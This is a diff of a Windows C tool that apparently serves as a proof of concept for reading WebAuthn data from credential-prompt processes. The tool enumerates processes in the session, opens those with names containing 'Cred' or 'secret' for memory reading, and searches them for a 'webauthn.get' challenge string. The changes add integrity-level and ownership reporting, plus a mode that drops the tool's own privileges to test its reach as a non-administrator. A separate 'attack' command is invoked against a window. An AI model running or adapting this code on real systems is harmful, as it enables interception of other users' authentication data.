@@ -423,7 +423,31 @@ static void make_wanted(char *text, size_t size) {
   snprintf(text, size, "{\"type\":\"webauthn.%s\",\"challenge\":\"", "get");
 }
 
-static int search(void) {
+/// Whose program it is, and its level: 2000 is that of usual programs, 3000 that of an administrator's.
+static void describe(DWORD number, const wchar_t *name) {
+  BYTE buffer[1024];
+  DWORD size, level = 0;
+  HANDLE process = OpenProcess(PROCESS_QUERY_LIMITED_INFORMATION, FALSE, number), token = NULL, own = NULL;
+  int is_own = 0;
+  if (process && OpenProcessToken(process, TOKEN_QUERY, &token) && OpenProcessToken(GetCurrentProcess(), TOKEN_QUERY, &own)) {
+    BYTE self[1024];
+    is_own = GetTokenInformation(token, TokenUser, buffer, sizeof buffer, &size)
+      && GetTokenInformation(own, TokenUser, self, sizeof self, &size)
+      && EqualSid(((TOKEN_USER *)buffer)->User.Sid, ((TOKEN_USER *)self)->User.Sid);
+    if (GetTokenInformation(token, TokenIntegrityLevel, buffer, sizeof buffer, &size)) {
+      PSID label = ((TOKEN_MANDATORY_LABEL *)buffer)->Label.Sid;
+      level = *GetSidSubAuthority(label, *GetSidSubAuthorityCount(label) - 1);
+    }
+  }
+  printf("        %ls: %s, integrity %lx\n", name, !level ? "unknown account" : is_own ? "the user's own" : "another account", level);
+}
+
+static int search(int is_same_level) {
+  // An administrator could read everything. This leaves the user and the level, as on a computer where the
+  // person is no administrator and Windows' own programs run at the same level as every other one.
+  HANDLE own;
+  if (is_same_level && OpenProcessToken(GetCurrentProcess(), TOKEN_ADJUST_PRIVILEGES, &own))
+    AdjustTokenPrivileges(own, TRUE, NULL, 0, NULL, NULL);
   char wanted[60];
   make_wanted(wanted, sizeof wanted);
   WTS_PROCESS_INFOW *all;
@@ -435,8 +459,10 @@ static int search(void) {
     if (all[i].SessionId != session || all[i].ProcessId == GetCurrentProcessId()) continue;
     HANDLE process = OpenProcess(PROCESS_VM_READ | PROCESS_QUERY_INFORMATION, FALSE, all[i].ProcessId);
     // Which program shows Windows' own window, and whether this one can read it.
-    if (wcsstr(all[i].pProcessName, L"Cred") || wcsstr(all[i].pProcessName, L"secret"))
-      printf("        %ls: %s\n", all[i].pProcessName, process ? "can be read" : "cannot be read");
+    if (wcsstr(all[i].pProcessName, L"Cred") || wcsstr(all[i].pProcessName, L"secret")) {
+      printf("        %ls: %s, error %lu\n", all[i].pProcessName, process ? "can be read" : "cannot be read", process ? 0 : GetLastError());
+      describe(all[i].ProcessId, all[i].pProcessName);
+    }
     if (!process) continue;
     opened++;
     if (search_in(process, wanted, strlen(wanted))) {
@@ -460,7 +486,7 @@ int wmain(int count, wchar_t **words) {
     return wcscmp(kind, L"Windows.UI.Core.CoreWindow") ? 0 : (int)process;
   }
   if (count > 2 && !wcscmp(words[1], L"window")) return attack(words[2]);
-  if (count > 1 && !wcscmp(words[1], L"search")) return search();
+  if (count > 1 && !wcscmp(words[1], L"search")) return search(count > 2);
   if (count > 1 && !wcscmp(words[1], L"hold")) {
     char *text = malloc(200);
     make_wanted(text, 200);
